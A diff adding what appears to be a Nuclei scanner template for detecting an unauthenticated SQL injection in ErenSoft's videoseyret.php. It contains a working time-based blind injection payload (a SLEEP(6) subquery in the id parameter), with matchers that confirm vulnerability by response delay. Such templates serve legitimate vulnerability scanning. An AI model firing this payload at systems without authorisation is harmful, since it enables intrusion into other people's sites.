@@ -1,0 +1,31 @@
+id: erensoft-sqli
+info:
+  name: ErenSoft - SQL Injection
+  severity: high
+  tags:
+  - sqli
+  - unauth
+  - erensoft
+  - vuln
+requests:
+- raw:
+  - '@timeout: 20s
+
+    GET /videoseyret.php?id=95%20AND%20(SELECT%204581%20FROM%20(SELECT(SLEEP(6)))NyiX) HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - duration >= 6
+    - status_code == 200
+    - contains(content_type, "text/html") && contains(body, "videoseyret")
+    condition: and
+  - type: word
+    part: body
+    condition: or
+    words:
+    - class="entry-title"
